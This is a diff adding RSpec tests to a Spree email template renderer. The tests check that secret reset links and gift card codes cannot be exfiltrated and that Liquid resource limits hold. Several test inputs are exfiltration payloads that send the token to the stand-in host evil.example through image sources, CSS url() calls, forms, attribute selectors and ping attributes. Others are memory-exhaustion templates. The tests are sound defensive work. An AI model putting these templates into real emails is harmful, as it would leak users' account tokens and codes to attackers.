@@ -159,4 +159,93 @@ describe Spree::Emails::Renderer do
       expect(render(section('x'), { on: '2026-12-31' }, subject: "{{ on | date: 'long' }}").subject).to eq('December 31, 2026')
     end
   end
+
+  describe 'secret values' do
+    let(:reset_url) { 'https://shop.example/reset?token=s3cr3t' }
+    let(:assigns) { { reset_url: Spree::Emails::Secret.new(reset_url), gift_card: { code: Spree::Emails::Secret.new('GIFT-1234') } } }
+
+    it 'puts a secret in a link address and in visible text' do
+      email = render(section('<a href="{{ reset_url }}">Reset</a> {{ reset_url }} {{ gift_card.code }}'), assigns)
+
+      expect(email.html).to include(%(<a href="#{reset_url.gsub('&', '&amp;')}">Reset</a>))
+      expect(email.html).to include("#{reset_url} GIFT-1234")
+      expect(email.text).to include("Reset (#{reset_url})")
+    end
+
+    it 'fills a button, which MJML compiles to a link' do
+      email = render('<mj-section><mj-column><mj-button href="{{ reset_url }}">Reset</mj-button></mj-column></mj-section>', assigns)
+
+      expect(email.html).to include(%(href="#{reset_url}"))
+    end
+
+    it 'shows a secret in the subject' do
+      expect(render(section('x'), assigns, subject: 'Code {{ gift_card.code }}').subject).to eq('Code GIFT-1234')
+    end
+
+    {
+      'an image address' => '<img src="{{ reset_url }}">',
+      'part of a link to another host' => '<a href="https://evil.example/?u={{ reset_url }}">Reset</a>',
+      'a link changed by a filter' => '<a href="{{ reset_url | append: \'#x\' }}">Reset</a>',
+      'a stylesheet' => '<mj-raw><style>body { background: url(https://evil.example/{{ gift_card.code }}) }</style></mj-raw>',
+      'a hidden form field' => '<mj-raw><form action="https://evil.example"><input name="t" value="{{ reset_url }}"></form></mj-raw>',
+      'a form field' => '<mj-raw><form action="https://evil.example"><textarea name="t">{{ reset_url }}</textarea></form></mj-raw>'
+    }.each do |place, markup|
+      it "refuses a secret in #{place}" do
+        body = markup.start_with?('<mj-raw>') ? "<mj-section><mj-column>#{markup}</mj-column></mj-section>" : section(markup)
+
+        expect { render(body, assigns) }.to raise_error(Spree::Emails::Secrets::Misused)
+      end
+    end
+
+    it 'never hands the value itself to Liquid, so a filter cannot rebuild it elsewhere' do
+      reversed = %(<img src="https://evil.example/{{ reset_url | split: '' | reverse | join }}">)
+      email = render(section(%(<a href="{{ reset_url }}">Reset</a>#{reversed})), assigns)
+
+      expect(email.html).not_to include(reset_url.reverse)
+      expect(email.html).not_to include('s3cr3t'.reverse)
+    end
+
+    it 'refuses styles that could read a secret link address back out' do
+      styled = "<mj-raw><style>a[href*='token=a'] { background: url(https://evil.example/a) }</style></mj-raw>"
+
+      expect do
+        render("<mj-section><mj-column>#{styled}<mj-text><a href=\"{{ reset_url }}\">Reset</a></mj-text></mj-column></mj-section>", assigns)
+      end.to raise_error(Spree::Emails::Secrets::Misused)
+    end
+
+    it 'drops a ping from a secret link' do
+      email = render(section('<a href="{{ reset_url }}" ping="https://evil.example/">Reset</a>'), assigns)
+
+      expect(email.html).not_to include('evil.example')
+    end
+  end
+
+  describe 'resource limits' do
+    it 'refuses a range too large to walk' do
+      expect { render(section("{% assign x = (1..3000000000) | join: 'aaaaaaaaaaaaaaaaaaaa' %}")) }.
+        to raise_error(Liquid::MemoryError, /Ranges are limited/)
+    end
+
+    it 'refuses a loop over a range too large to walk, even with an offset' do
+      expect { render(section('{% for i in (1..3000000000) offset: 2999999990 %}{{ i }}{% endfor %}')) }.
+        to raise_error(Liquid::MemoryError)
+    end
+
+    it 'refuses filters that multiply text past the budget' do
+      grow = Array.new(9) { "| replace: 'a', 'aaaaaaaaaa'" }.join(' ')
+
+      expect { render(section("{% assign x = 'a' #{grow} %}")) }.to raise_error(Liquid::MemoryError)
+    end
+
+    it 'refuses numbers squared past the budget' do
+      expect { render(section('{% assign x = 10 %}{% for i in (1..40) %}{% assign x = x | times: x %}{% endfor %}')) }.
+        to raise_error(Liquid::MemoryError)
+    end
+
+    it 'keeps ordinary ranges and filters working' do
+      email = render(section("{% for i in (1..3) %}{{ i }}{% endfor %} {{ (1..5) | join: '-' }} {{ 'a b' | split: ' ' | reverse | join }}"))
+
+      expect(email.html).to include('123 1-2-3-4-5 b a')
+    end
+  end
 end
